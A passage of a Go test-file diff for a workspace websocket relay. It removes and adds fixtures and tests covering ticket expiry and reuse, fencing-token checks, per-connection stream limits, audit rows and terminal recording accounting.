+			if row.CastBytes <= 0 || used != initialUsage+row.CastBytes {
+				t.Fatalf("accepted recording charge=%d want=%d", used, initialUsage+row.CastBytes)
+			}
+			var count int
+			if err := usagePostgresAdmin(t, f.service).QueryRowContext(t.Context(), "SELECT count(*) FROM archive_object_owners WHERE organization_id=$1 AND owner_kind='workspace-terminal-recording' AND owner_id=$2", f.project.OrganizationID, actionstore.ArchiveOwnerID(f.project.ID, state.ID)).Scan(&count); err != nil {
+				return err
+			}
+			if count != 1 {
+				t.Fatalf("corrective recording retained stale archive owners=%d want1", count)
+			}
+			return nil
+		}); err != nil {
+			t.Fatal(err)
+		}
+	})
 }
 
 // withTerminal is the fixture option that reports and binds the terminal
@@ -95,105 +658,7 @@ type relayFixture struct {
 // the relay protocol), so it is the only one that can reach the per-connection limit.
 func withTerminal(fixture *relayFixture) { fixture.terminal = true }
 
-// withTerminalReportedButDisabled reports the terminal capability and leaves
-// the setting off, which is the shape a runner that serves terminals has on an
-// organization that has not turned them on.
-func withTerminalReportedButDisabled(fixture *relayFixture) {
-	fixture.terminal = true
-	fixture.terminalDisabled = true
-}
-
-// withoutRecording turns workspaces.terminal.record off. A terminal with it off
-// is still a terminal; it just leaves nothing behind.
-func withoutRecording(fixture *relayFixture) { fixture.noRecording = true }
-
-// withExec is the fixture option that reports and binds the exec surface, so
-// the workspace may carry project action runs.
-func withExec(fixture *relayFixture) { fixture.exec = true }
-
-// withReadOnlyExec reports exec and then holds the workspace read-only, which
-// is the shape a workspace opened on a running attempt has.
-func withReadOnlyExec(fixture *relayFixture) {
-	fixture.exec = true
-	fixture.readOnly = true
-}
-
-// withGit reports and requires the git capability, so the workspace serves the
-// header's git action group. It goes in `requires` as well as
-// in the report, because the claim gate matches `requires` against what the
-// runner reported and a workspace that only reported it would still be
-// dispatchable to a runner that could not serve it.
 func withGit(fixture *relayFixture) { fixture.git = true }
-
-const relayHubClockLag = time.Hour
-
-func newRelayFixture(t *testing.T, options ...func(*relayFixture)) *relayFixture {
-	t.Helper()
-	fixture := &relayFixture{clock: time.Now().UTC().Truncate(time.Microsecond).Add(-relayHubClockLag)}
-	for _, option := range options {
-		option(fixture)
-	}
-	recording := !fixture.noRecording
-	f := newDefaultNativeFixture(t, Config{
-		Workspace: &WorkspaceConfig{Enabled: true,
-			Terminal: WorkspaceTerminalConfig{
-				Enabled: fixture.terminal && !fixture.terminalDisabled,
-				Record:  &recording,
-			}},
-		Clock: func() time.Time {
-			fixture.mu.Lock()
-			defer fixture.mu.Unlock()
-			return fixture.clock
-		},
-	})
-	fixture.nativeFixture = f
-	service := f.service
-	policy := hubTestPolicy()
-	approveHubTestPolicy(t, service, fixture.base+"/policy", policy)
-	fixture.server = httptest.NewServer(service.echo)
-	t.Cleanup(fixture.server.Close)
-
-	fixture.runner = prepareRunner(t, fixture.nativeFixture, runnerauth.Read, runnerauth.Collaborate,
-		runnerauth.Claim, runnerauth.Heartbeat, runnerauth.Events)
-	fixture.runner.enroll(t)
-	fixture.reportCapabilities(t, fixture.capabilities())
-
-	issue := fixture.create(t, "subject")
-	requires := []string{workspacesession.CapabilityFiles}
-	if fixture.git {
-		requires = append(requires, workspacesession.CapabilityGit)
-	}
-	fixture.workspace = fixture.open(t, map[string]any{
-		"idempotency_key": "ws-1", "work_item_id": string(issue.WorkItemID), "requires": requires,
-	})
-	fixture.item = fixture.dispatchItem(t)
-	fixture.lease = fixture.claim(t)
-	fixture.bind(t)
-	if fixture.readOnly {
-		fixture.markReadOnly(t)
-	}
-	return fixture
-}
-
-// capabilities is what the runner reports and binds with.
-func (f *relayFixture) capabilities() workspacesession.Capabilities {
-	return workspacesession.Capabilities{
-		Files: true, Diff: true, Terminal: f.terminal, Exec: f.exec, Git: f.git,
-	}
-}
-
-// markReadOnly puts the workspace in the state the workspace session contract gives a workspace
-// opened on an attempt that is still running: the person may look at the
-// worktree the model is editing and may not type into it.
-//
-// It writes the column rather than staging a running attempt, because
-// read_only is set once at creation and never changed afterwards -- so the row
-// this writes is exactly the row the hub would hold, and the alternative would
-// be an attempt, a lease and a dispatch to assert one boolean.
-func (f *relayFixture) markReadOnly(t *testing.T) {
-	t.Helper()
-	f.updateWorkspace(t, func(arg *postgres.WorkspaceUpdate) { arg.ReadOnly = true })
-}
 
 // record reads the workspace row the relay fences against, for the checks that
 // are tested against the database rather than over a socket.
@@ -210,161 +675,6 @@ func (f *relayFixture) record(t *testing.T) workspaceRecord {
 	return relayWorkspaceRecord(row)
 }
 
-// reportCapabilities is the runner's heartbeat carrying what it can serve for a
-// workspace, beside the provider report.
-func (f *relayFixture) reportCapabilities(t *testing.T, capabilities workspacesession.Capabilities) {
-	t.Helper()
-	report := providercapacity.Report{Provider: "openai", Backend: "codex", AccountAlias: "relay",
-		Models: []string{"test-model"}, MaxConcurrent: 4, Availability: "available", ObservedAt: f.at()}
-	response := performHubAPIRequest(t, f.service, http.MethodPost,
-		f.base+"/machines/"+string(f.runner.binding.MachineID)+"/heartbeat", f.runner.redemption.Credential,
-		map[string]any{
-			"display_name": "runner", "capacity": 8, "version": "test", "backend_isolation": f.runner.redemption.BackendIsolation,
-			"provider_reports": []providercapacity.Report{report}, "workspace_capabilities": capabilities,
-			"workspace_isolation":    workspacesession.IsolationContainer,
-			"capacity_configuration": runnerauth.CapacityConfig{Revision: strings.Repeat("c", 64), LocalLimit: 8, ClientLimit: 8, RuntimeLimit: 8, Manageable: true, ObservedAt: f.at()},
-		})
-	requireNativeStatus(t, response, http.StatusOK)
-}
-
-func (f *relayFixture) at() time.Time {
-	f.mu.Lock()
-	defer f.mu.Unlock()
-	return f.clock
-}
-
-func (f *relayFixture) advance(d time.Duration) {
-	f.mu.Lock()
-	defer f.mu.Unlock()
-	f.clock = f.clock.Add(d)
-}
-
-// open requests a workspace and returns its id.
-func (f *relayFixture) open(t *testing.T, body map[string]any) string {
-	t.Helper()
-	response := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/workspaces", f.token, body)
-	requireNativeStatus(t, response, http.StatusCreated)
-	var session workspacesession.Session
-	decodeHubResponse(t, response, &session)
-	return session.ID
-}
-
-// dispatchItem is the native issue the hub created to dispatch the workspace.
-func (f *relayFixture) dispatchItem(t *testing.T) string {
-	t.Helper()
-	var page claimstore.CandidatePage
-	if err := f.service.accessRead(t.Context(), f.project.OrganizationID, func(reader tenantstore.Reader) error {
-		var err error
-		page, err = reader.CandidatePage(t.Context(), claimstore.CandidateQuery{ProjectID: f.project.ID, WorkspaceLane: true, AvailableAt: f.at(), Limit: 1})
-		return err
-	}); err != nil {
-		t.Fatal(err)
-	}
-	if len(page.Items) != 1 {
-		t.Fatalf("workspace dispatch candidates=%+v, want one", page.Items)
-	}
-	return string(page.Items[0].WorkItemID)
-}
-
-// claim takes the workspace item's lease for the fixture's runner.
-func (f *relayFixture) claim(t *testing.T) tracker.NativeLease {
-	t.Helper()
-	// Exactly what hubclient.WorkspaceClaimer sends: the workspace capability,
-	// which is what the candidate query offers workspace items against,
-	// and no local model selection, because a
-	// workspace session runs no model.
-	response := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/claims", f.runner.redemption.Credential,
-		tracker.NativeClaim{PolicyID: hubTestPolicy().ID, WorkItemID: tracker.NativeWorkItemID(f.item),
-			MachineID: f.runner.binding.MachineID, SessionID: "relay-session", TTLSeconds: 90, ProtocolMajor: 2,
-			Capabilities: []string{"native_issues", "scoped_collaboration", tracker.NativeWorkspaceCapability}})
-	requireNativeStatus(t, response, http.StatusOK)
-	var lease tracker.NativeLease
-	decodeHubResponse(t, response, &lease)
-	return lease
-}
-
-// bind takes the workspace to ready, which is the only state the relay serves.
-func (f *relayFixture) bind(t *testing.T) {
-	t.Helper()
-	identity := map[string]any{"lease_id": f.lease.ID, "fencing_token": strconv.FormatInt(int64(f.lease.FencingToken), 10)}
-	body := map[string]any{
-		"lease_id": identity["lease_id"], "fencing_token": identity["fencing_token"],
-		"capabilities": f.capabilities(),
-		"isolation":    workspacesession.IsolationContainer,
-	}
-	response := performHubAPIRequest(t, f.service, http.MethodPost,
-		f.base+"/workspaces/"+f.workspace+"/worker/bind", f.runner.redemption.Credential, body)
-	requireNativeStatus(t, response, http.StatusOK)
-	body["state"] = workspacesession.StateReady
-	body["head_sha"] = "abc123"
-	response = performHubAPIRequest(t, f.service, http.MethodPost,
-		f.base+"/workspaces/"+f.workspace+"/worker/heartbeat", f.runner.redemption.Credential, body)
-	requireNativeStatus(t, response, http.StatusOK)
-}
-
-// ticket mints a relay ticket for the operator token.
-func (f *relayFixture) ticket(t *testing.T) string {
-	t.Helper()
-	response := performHubAPIRequest(t, f.service, http.MethodPost,
-		f.base+"/workspaces/"+f.workspace+"/relay-tickets", f.token, map[string]any{})
-	requireNativeStatus(t, response, http.StatusCreated)
-	var minted workspaceRelayTicketResponse
-	decodeHubResponse(t, response, &minted)
-	return minted.Ticket
-}
-
-// socketURL turns a hub path into the websocket URL of the test server.
-func (f *relayFixture) socketURL(path string) string {
-	return "ws" + strings.TrimPrefix(f.server.URL, "http") + path
-}
-
-// dialPerson opens a person connection with a fresh ticket.
-func (f *relayFixture) dialPerson(t *testing.T) *relayClient {
-	t.Helper()
-	ticket := f.ticket(t)
-	url := f.socketURL(f.base + "/workspaces/" + f.workspace + "/relay?ticket=" + ticket)
-	before := f.attachedConnections()
-	client := f.dial(t, url, http.Header{"Authorization": {"Bearer " + f.token}})
-	f.awaitAttached(t, before)
-	return client
-}
-
-// dialRunner opens the workspace's runner connection.
-func (f *relayFixture) dialRunner(t *testing.T) *relayClient {
-	t.Helper()
-	url := f.socketURL(f.base + "/workspaces/" + f.workspace + "/worker/relay")
-	before := f.attachedConnections()
-	client := f.dial(t, url, http.Header{
-		"Authorization":          {"Bearer " + f.runner.redemption.Credential},
-		"X-Detent-Lease":         {string(f.lease.ID)},
-		"X-Detent-Fencing-Token": {strconv.FormatInt(int64(f.lease.FencingToken), 10)},
-	})
-	f.awaitAttached(t, before)
-	return client
-}
-
-// attachedConnections reports how many connections have ever joined the relay.
-func (f *relayFixture) attachedConnections() uint64 {
-	return f.service.workspaces.relay.Attachments()
-}
-
-// awaitAttached waits until the relay has registered a connection since
-// before was read. A dial returns once the upgrade completes, which is before
-// the hub registers the connection, so a test that acts straight after a dial
-// would otherwise race the registration: a frame sent to a runner not yet
-// attached is answered "no runner", and a workspace closed before a person
-// attached never reaches that person. The counter only rises, so a connection
-// that joined and was closed again is still seen.
-func (f *relayFixture) awaitAttached(t *testing.T, before uint64) {
-	t.Helper()
-	testenv.WaitUntil(t, t.Context(), func() error {
-		if f.attachedConnections() <= before {
-			return errors.New("the dialled connection never joined the relay")
-		}
-		return nil
-	})
-}
-
 // advanceServing moves the clock forward with the runner still heartbeating,
 // which is what a live runner does while a person's tab is closed. Moving the
 // clock alone would let the next maintenance sweep find two missed heartbeats
@@ -375,76 +685,6 @@ func (f *relayFixture) advanceServing(t *testing.T, d time.Duration) {
 	f.updateWorkspace(t, func(arg *postgres.WorkspaceUpdate) { arg.LastHeartbeatAt = new(f.at()) })
 }
 
-func (f *relayFixture) dial(t *testing.T, url string, header http.Header) *relayClient {
-	t.Helper()
-	ctx := testenv.WaitContext(t, t.Context())
-	socket, response, err := websocket.Dial(ctx, url, &websocket.DialOptions{HTTPHeader: header})
-	closeRelayDial(response)
-	if err != nil {
-		t.Fatalf("dial %s: %v", url, err)
-	}
-	socket.SetReadLimit(relayReadLimit)
-	client := &relayClient{t: t, socket: socket}
-	t.Cleanup(func() { _ = socket.Close(websocket.StatusNormalClosure, "test over") })
-	return client
-}
-
-// relayClient is one side of a relay conversation in a test.
-type relayClient struct {
-	t      *testing.T
-	socket *websocket.Conn
-}
-
-func (c *relayClient) send(frame workspacesession.Frame) {
-	c.t.Helper()
-	encoded, err := json.Marshal(frame)
-	if err != nil {
-		c.t.Fatal(err)
-	}
-	ctx := testenv.WaitContext(c.t, c.t.Context())
-	if err := c.socket.Write(ctx, websocket.MessageText, encoded); err != nil {
-		c.t.Fatalf("write frame: %v", err)
-	}
-}
-
-// receive reads the next frame, failing the test rather than hanging when none
-// arrives: a relay bug shows up as silence, and a test that hangs on silence
-// tells nobody which frame went missing.
-func (c *relayClient) receive() workspacesession.Frame {
-	c.t.Helper()
-	ctx := testenv.WaitContext(c.t, c.t.Context())
-	kind, data, err := c.socket.Read(ctx)
-	if err != nil {
-		c.t.Fatalf("read frame: %v", err)
-	}
-	if kind != websocket.MessageText {
-		c.t.Fatalf("frame message type = %v, want text", kind)
-	}
-	var frame workspacesession.Frame
-	if err := json.Unmarshal(data, &frame); err != nil {
-		c.t.Fatalf("decode frame %q: %v", data, err)
-	}
-	return frame
-}
-
-// expectClosed asserts the socket ends rather than delivering another frame.
-func (c *relayClient) expectClosed() {
-	c.t.Helper()
-	ctx := testenv.WaitContext(c.t, c.t.Context())
-	for {
-		kind, data, err := c.socket.Read(ctx)
-		if err != nil {
-			return
-		}
-		// A close is announced with an error frame before the socket ends, so
-		// one more frame is expected; anything after it is not.
-		if kind == websocket.MessageText && json.Valid(data) {
-			continue
-		}
-		c.t.Fatalf("expected the socket to close, read %q", data)
-	}
-}
-
 func filesListFrame(path string) workspacesession.Frame {
 	payload, err := workspacesession.Encode(workspacesession.FilesRequest{Path: path})
 	if err != nil {
@@ -453,46 +693,24 @@ func filesListFrame(path string) workspacesession.Frame {
 	return workspacesession.Frame{Channel: workspacesession.ChannelFiles, Type: workspacesession.TypeFilesList, Payload: payload}
 }
 
-func TestWorkspaceRelayForwardsAFilesRequestAndItsAnswer(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	person.send(filesListFrame("internal"))
-	forwarded := runner.receive()
-	if forwarded.Channel != workspacesession.ChannelFiles || forwarded.Type != workspacesession.TypeFilesList {
-		t.Fatalf("runner received %+v", forwarded)
-	}
-	// The hub allocates the stream, so the person never chooses an id and a
-	// second tab cannot name the first one's stream.
-	connection, index, err := workspacesession.ParseStreamID(forwarded.Stream)
-	if err != nil || index != 1 || connection == "" {
-		t.Fatalf("stream id %q: %v", forwarded.Stream, err)
-	}
-	if forwarded.Seq != 1 {
-		t.Fatalf("runner-bound seq = %d, want 1", forwarded.Seq)
-	}
-	// The actor is stamped by the hub and never supplied by the client, which
-	// is what lets a runner audit what it was asked to do and by whom.
-	if forwarded.Actor == nil || forwarded.Actor.PrincipalID == "" || forwarded.Actor.ConnectionID != connection {
-		t.Fatalf("actor = %+v, want the hub's stamp for connection %q", forwarded.Actor, connection)
-	}
-
-	listed, err := workspacesession.Encode(workspacesession.FilesListed{Path: "internal", Entries: []workspacesession.FilesEntry{{Name: "hubserver", Kind: workspacesession.KindDir}}})
+// terminalOpenFrame is a person's `open` on the terminal channel. The relay protocol
+// gives every open its own PTY, so each one is a stream of its own.
+func terminalOpenFrame() workspacesession.Frame {
+	payload, err := workspacesession.Encode(map[string]any{"cols": 80, "rows": 24})
 	if err != nil {
-		t.Fatal(err)
+		panic(err)
 	}
-	runner.send(workspacesession.Frame{Channel: workspacesession.ChannelFiles, Stream: forwarded.Stream, Type: workspacesession.TypeFilesListed, Payload: listed})
-	answer := person.receive()
-	if answer.Type != workspacesession.TypeFilesListed || answer.Stream != forwarded.Stream || answer.Seq != 1 {
-		t.Fatalf("person received %+v", answer)
+	return workspacesession.Frame{Channel: workspacesession.ChannelTerminal, Type: workspacesession.TypeOpen, Payload: payload}
+}
+
+// gitFrame is a person's request on the git channel. All three requests share
+// one payload shape, so one helper serves status, commit and push.
+func gitFrame(requestType, message string) workspacesession.Frame {
+	payload, err := workspacesession.Encode(workspacesession.GitRequest{Message: message})
+	if err != nil {
+		panic(err)
 	}
-	// The runner never sees the hub's actor stamp echoed back at the person:
-	// it is the hub's own annotation on the runner-bound copy.
-	if answer.Actor != nil {
-		t.Fatalf("person-bound frame carried an actor: %+v", answer.Actor)
-	}
+	return workspacesession.Frame{Channel: workspacesession.ChannelGit, Type: requestType, Payload: payload}
 }
 
 func TestWorkspaceRelayAcknowledgementReleasesTheReplayBuffer(t *testing.T) {
@@ -523,257 +741,6 @@ func TestWorkspaceRelayAcknowledgementReleasesTheReplayBuffer(t *testing.T) {
 	// rather than assumed: a poll here is the only honest way to wait for
 	// another goroutine's effect.
 	waitFor(t, func() bool { return f.service.workspaces.relay.memoryUsed() < before })
-}
-
-// waitFor polls a condition until it holds or the test times out. The relay's
-// effects happen on its own goroutines, so a test that asserted immediately
-// would be asserting on a race rather than on behaviour.
-func waitFor(t *testing.T, condition func() bool) {
-	t.Helper()
-	testenv.WaitUntil(t, t.Context(), func() error {
-		if condition() {
-			return nil
-		}
-		return errors.New("the condition did not hold before the deadline")
-	})
-}
-
-func TestWorkspaceRelayRefusesASecondUseOfATicket(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	ticket := f.ticket(t)
-	url := f.socketURL(f.base + "/workspaces/" + f.workspace + "/relay?ticket=" + ticket)
-	header := http.Header{"Authorization": {"Bearer " + f.token}}
-	first := f.dial(t, url, header)
-	_ = first
-	ctx := testenv.WaitContext(t, t.Context())
-	refused, response, err := websocket.Dial(ctx, url, &websocket.DialOptions{HTTPHeader: header})
-	closeRelayDial(response)
-	if err == nil {
-		_ = refused.Close(websocket.StatusNormalClosure, "unexpected")
-		t.Fatal("a ticket is single use; the second connection must be refused")
-	}
-}
-
-func TestWorkspaceRelayRefusesAnExpiredTicket(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	ticket := f.ticket(t)
-	f.advance(workspacesession.TicketLifetime + time.Second)
-	url := f.socketURL(f.base + "/workspaces/" + f.workspace + "/relay?ticket=" + ticket)
-	ctx := testenv.WaitContext(t, t.Context())
-	refused, response, err := websocket.Dial(ctx, url, &websocket.DialOptions{
-		HTTPHeader: http.Header{"Authorization": {"Bearer " + f.token}},
-	})
-	closeRelayDial(response)
-	if err == nil {
-		_ = refused.Close(websocket.StatusNormalClosure, "unexpected")
-		t.Fatal("a ticket is worth 30 seconds; an expired one must be refused")
-	}
-}
-
-func TestWorkspaceRelayRefusesAnUpgradeWithoutATicket(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	ctx := testenv.WaitContext(t, t.Context())
-	refused, response, err := websocket.Dial(ctx, f.socketURL(f.base+"/workspaces/"+f.workspace+"/relay"), &websocket.DialOptions{
-		HTTPHeader: http.Header{"Authorization": {"Bearer " + f.token}},
-	})
-	closeRelayDial(response)
-	if err == nil {
-		_ = refused.Close(websocket.StatusNormalClosure, "unexpected")
-		t.Fatal("the upgrade carries no CSRF header, so a ticket is the only credential that may open it")
-	}
-}
-
-func TestWorkspaceRelaySupersedesASecondRunnerConnection(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	first := f.dialRunner(t)
-	second := f.dialRunner(t)
-
-	// Two runners answering one workspace would each be serving a different
-	// worktree, so the older connection is told exactly why it lost it.
-	notice := first.receive()
-	var payload workspacesession.ErrorPayload
-	if err := json.Unmarshal(notice.Payload, &payload); err != nil {
-		t.Fatal(err)
-	}
-	if payload.Code != workspacesession.CodeSuperseded {
-		t.Fatalf("first runner received %+v, want superseded", payload)
-	}
-	first.expectClosed()
-
-	person := f.dialPerson(t)
-	person.send(filesListFrame(""))
-	if forwarded := second.receive(); forwarded.Type != workspacesession.TypeFilesList {
-		t.Fatalf("the surviving runner received %+v", forwarded)
-	}
-}
-
-func TestWorkspaceRelayAnswersAnUnknownChannelWithoutClosingTheSocket(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	person.send(workspacesession.Frame{Channel: "agents", Type: "open"})
-	answer := person.receive()
-	var payload workspacesession.ErrorPayload
-	if err := json.Unmarshal(answer.Payload, &payload); err != nil {
-		t.Fatal(err)
-	}
-	if payload.Code != workspacesession.CodeInvalidFrame {
-		t.Fatalf("unknown channel answered %+v", payload)
-	}
-	// A client bug on one frame must not cost a person their session, so the
-	// next legal frame still reaches the runner.
-	person.send(filesListFrame(""))
-	if forwarded := runner.receive(); forwarded.Type != workspacesession.TypeFilesList {
-		t.Fatalf("the connection did not survive one bad frame: %+v", forwarded)
-	}
-}
-
-func TestWorkspaceRelayRefusesAChannelTheWorkspaceDoesNotServe(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	// The runner reported files and diff; a terminal is neither offered by
-	// the runner nor enabled for the organization, so the channel is refused
-	// rather than forwarded to a runner that cannot serve it.
-	person.send(workspacesession.Frame{Channel: workspacesession.ChannelTerminal, Type: workspacesession.TypeOpen})
-	answer := person.receive()
-	var payload workspacesession.ErrorPayload
-	if err := json.Unmarshal(answer.Payload, &payload); err != nil {
-		t.Fatal(err)
-	}
-	if payload.Code != workspacesession.CodeForbidden {
-		t.Fatalf("terminal channel answered %+v, want forbidden", payload)
-	}
-}
-
-// terminalOpenFrame is a person's `open` on the terminal channel. The relay protocol
-// gives every open its own PTY, so each one is a stream of its own.
-func terminalOpenFrame() workspacesession.Frame {
-	payload, err := workspacesession.Encode(map[string]any{"cols": 80, "rows": 24})
-	if err != nil {
-		panic(err)
-	}
-	return workspacesession.Frame{Channel: workspacesession.ChannelTerminal, Type: workspacesession.TypeOpen, Payload: payload}
-}
-
-// errorPayload decodes an error frame, failing the test when the frame is
-// something else: a test that reads "want stream_limit" out of a `listed` is
-// reporting the wrong thing.
-func errorPayload(t *testing.T, frame workspacesession.Frame) workspacesession.ErrorPayload {
-	t.Helper()
-	if frame.Type != workspacesession.TypeError {
-		t.Fatalf("frame %+v is not an error", frame)
-	}
-	var payload workspacesession.ErrorPayload
-	if err := json.Unmarshal(frame.Payload, &payload); err != nil {
-		t.Fatal(err)
-	}
-	return payload
-}
-
-func TestWorkspaceRelayEnforcesThePerConnectionStreamLimit(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withTerminal)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	// A terminal opens explicitly and every open is its own PTY, so this is
-	// the channel the per-connection limit is actually about.
-	for index := range workspacesession.MaxStreamsPerConnection {
-		person.send(terminalOpenFrame())
-		if forwarded := runner.receive(); forwarded.Type != workspacesession.TypeOpen {
-			t.Fatalf("stream %d was not forwarded: %+v", index, forwarded)
-		}
-	}
-	person.send(terminalOpenFrame())
-	if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeStreamLimit {
-		t.Fatalf("the ninth stream answered %+v, want stream_limit", payload)
-	}
-}
-
-// The sixth dogfood run's stream-accounting defect, in both halves.
-//
-// A Files client that never names a stream is not asking for a new one: the
-// channel is request/response and the connection has one conversation on it.
-// The hub used to allocate per request, so the ninth listing on a connection
-// was refused with stream_limit and the connection could never list again.
-func TestWorkspaceRelayReusesAStreamlessRequestChannelStream(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	// One more round than the per-connection limit, every one of them sent the
-	// way the dogfood client sent them: no stream field at all.
-	rounds := workspacesession.MaxStreamsPerConnection + 1
-	first := ""
-	for round := range rounds {
-		person.send(filesListFrame("."))
-		forwarded := runner.receive()
-		if forwarded.Type != workspacesession.TypeFilesList {
-			t.Fatalf("round %d answered %+v, want the list forwarded", round+1, forwarded)
-		}
-		if first == "" {
-			first = forwarded.Stream
-		}
-		if forwarded.Stream != first {
-			t.Fatalf("round %d ran on stream %q, want %q", round+1, forwarded.Stream, first)
-		}
-		// seq is per stream per direction from 1, so a reused stream counts up
-		// rather than restarting.
-		if forwarded.Seq != int64(round+1) {
-			t.Fatalf("round %d had seq %d, want %d", round+1, forwarded.Seq, round+1)
-		}
-	}
-	if _, index, err := workspacesession.ParseStreamID(first); err != nil || index != 1 {
-		t.Fatalf("stream id %q: %v", first, err)
-	}
-}
-
-// A close gives the slot back. Without that the count that refuses the next
-// stream is describing streams nobody holds.
-func TestWorkspaceRelayReclaimsAClosedStreamTowardTheLimit(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t, withTerminal)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	opened := make([]string, 0, workspacesession.MaxStreamsPerConnection)
-	for range workspacesession.MaxStreamsPerConnection {
-		person.send(terminalOpenFrame())
-		opened = append(opened, runner.receive().Stream)
-	}
-	person.send(terminalOpenFrame())
-	if payload := errorPayload(t, person.receive()); payload.Code != workspacesession.CodeStreamLimit {
-		t.Fatalf("the ninth open answered %+v, want stream_limit", payload)
-	}
-
-	person.send(workspacesession.Frame{Channel: workspacesession.ChannelTerminal, Stream: opened[0], Type: workspacesession.TypeClose})
-	if answer := person.receive(); answer.Type != workspacesession.TypeClosed || answer.Stream != opened[0] {
-		t.Fatalf("close answered %+v, want closed on %q", answer, opened[0])
-	}
-	if forwarded := runner.receive(); forwarded.Type != workspacesession.TypeClose {
-		t.Fatalf("the runner was not told to close: %+v", forwarded)
-	}
-
-	// The freed slot is usable, and it is a new stream rather than the closed
-	// id handed out a second time.
-	person.send(terminalOpenFrame())
-	forwarded := runner.receive()
-	if forwarded.Type != workspacesession.TypeOpen {
-		t.Fatalf("the open after a close answered %+v", forwarded)
-	}
-	if slices.Contains(opened, forwarded.Stream) {
-		t.Fatalf("stream %q reuses an id already handed out: %v", forwarded.Stream, opened)
-	}
 }
 
 func TestWorkspaceRelayResumesAStreamWithinTheWindow(t *testing.T) {
@@ -836,405 +803,6 @@ func TestWorkspaceRelayRefusesAResumePastTheWindow(t *testing.T) {
 	}
 }
 
-func TestWorkspaceRelayClosesEveryConnectionWhenTheWorkspaceEnds(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	runner := f.dialRunner(t)
-	person := f.dialPerson(t)
-
-	response := performHubAPIRequest(t, f.service, http.MethodDelete, f.base+"/workspaces/"+f.workspace, f.token, nil)
-	requireNativeStatus(t, response, http.StatusNoContent)
-	for _, client := range []*relayClient{person, runner} {
-		notice := client.receive()
-		var payload workspacesession.ErrorPayload
-		if err := json.Unmarshal(notice.Payload, &payload); err != nil {
-			t.Fatal(err)
-		}
-		if payload.Code != workspacesession.CodeWorkspaceClosed {
-			t.Fatalf("close notice = %+v, want workspace_closed", payload)
-		}
-		client.expectClosed()
-	}
-}
-
-func TestWorkspaceRelayTellsAPersonWhenNoRunnerIsServing(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	person := f.dialPerson(t)
-	person.send(filesListFrame(""))
-	answer := person.receive()
-	var payload workspacesession.ErrorPayload
-	if err := json.Unmarshal(answer.Payload, &payload); err != nil {
-		t.Fatal(err)
-	}
-	// An unanswered request is indistinguishable from a slow one, and only
-	// the hub knows which this is.
-	if payload.Code != workspacesession.CodeStaleExecution {
-		t.Fatalf("with no runner attached the person received %+v", payload)
-	}
-}
-
-func TestWorkspaceRelayWritesAnAuditRowForEveryPersonConnection(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	f.dialRunner(t)
-	person := f.dialPerson(t)
-	person.send(filesListFrame(""))
-
-	readRows := func() ([]postgres.RelaySession, error) {
-		var rows []postgres.RelaySession
-		err := f.service.accessRead(t.Context(), f.project.OrganizationID, func(reader tenantstore.Reader) error {
-			var err error
-			rows, err = reader.(postgres.RelayActionReader).RelaySessions(t.Context(), postgres.RelaySessionsInput{OrganizationID: f.project.OrganizationID, ProjectID: f.project.ID, WorkspaceID: f.workspace, Limit: 2})
-			return err
-		})
-		return rows, err
-	}
-	waitFor(t, func() bool { rows, err := readRows(); return err == nil && len(rows) == 1 })
-	_ = person.socket.Close(websocket.StatusNormalClosure, "done")
-	waitFor(t, func() bool {
-		rows, err := readRows()
-		return err == nil && len(rows) == 1 && rows[0].ClosedAt != nil && rows[0].BytesIn > 0 && rows[0].CloseReason != ""
-	})
-}
-
-func TestWorkspaceRelayRefusesARunnerSocketThatIsNotTheWorkspacesOwner(t *testing.T) {
-	t.Parallel()
-	f := newRelayFixture(t)
-	url := f.socketURL(f.base + "/workspaces/" + f.workspace + "/worker/relay")
-	ctx := testenv.WaitContext(t, t.Context())
-	refused, response, err := websocket.Dial(ctx, url, &websocket.DialOptions{HTTPHeader: http.Header{
-		"Authorization":          {"Bearer " + f.runner.redemption.Credential},
-		"X-Detent-Lease":         {string(f.lease.ID)},
-		"X-Detent-Fencing-Token": {strconv.FormatInt(int64(f.lease.FencingToken)+1, 10)},
-	}})
-	closeRelayDial(response)
-	if err == nil {
-		_ = refused.Close(websocket.StatusNormalClosure, "unexpected")
-		t.Fatal("a stale fencing token must not open the runner relay")
-	}
-}
-
-// closeRelayDial releases the upgrade response a dial hands back, refused or
-// not. Leaving it open leaks the connection back to the transport pool, and a
-// test that leaks one per case eventually stops proving anything about the
-// server's own limits.
-func closeRelayDial(response *http.Response) {
-	if response == nil || response.Body == nil {
-		return
-	}
-	response.Body.Close()
-}
-
-// The exec channel. The hub forwards it like any
-// other channel and it also records it: the run's row is what a person comes
-// back to after the tab is closed, and it is the only record a run nobody
-// watched leaves.
-
-// action authors one project action and returns it.
-func (f *relayFixture) action(t *testing.T, name, command string) workspacesession.Action {
-	t.Helper()
-	response := performHubAPIRequest(t, f.service, http.MethodPost, f.base+"/actions", f.token,
-		map[string]any{"idempotency_key": hubapi.NewID("actkey"), "name": name, "command": command})
-	requireNativeStatus(t, response, http.StatusCreated)
-	var authored workspacesession.Action
-	decodeHubResponse(t, response, &authored)
-	return authored
-}
-
-// queuedRun queues a run of an action on the fixture's workspace.
-func (f *relayFixture) queuedRun(t *testing.T, action workspacesession.Action) string {
-	t.Helper()
-	response := performHubAPIRequest(t, f.service, http.MethodPost,
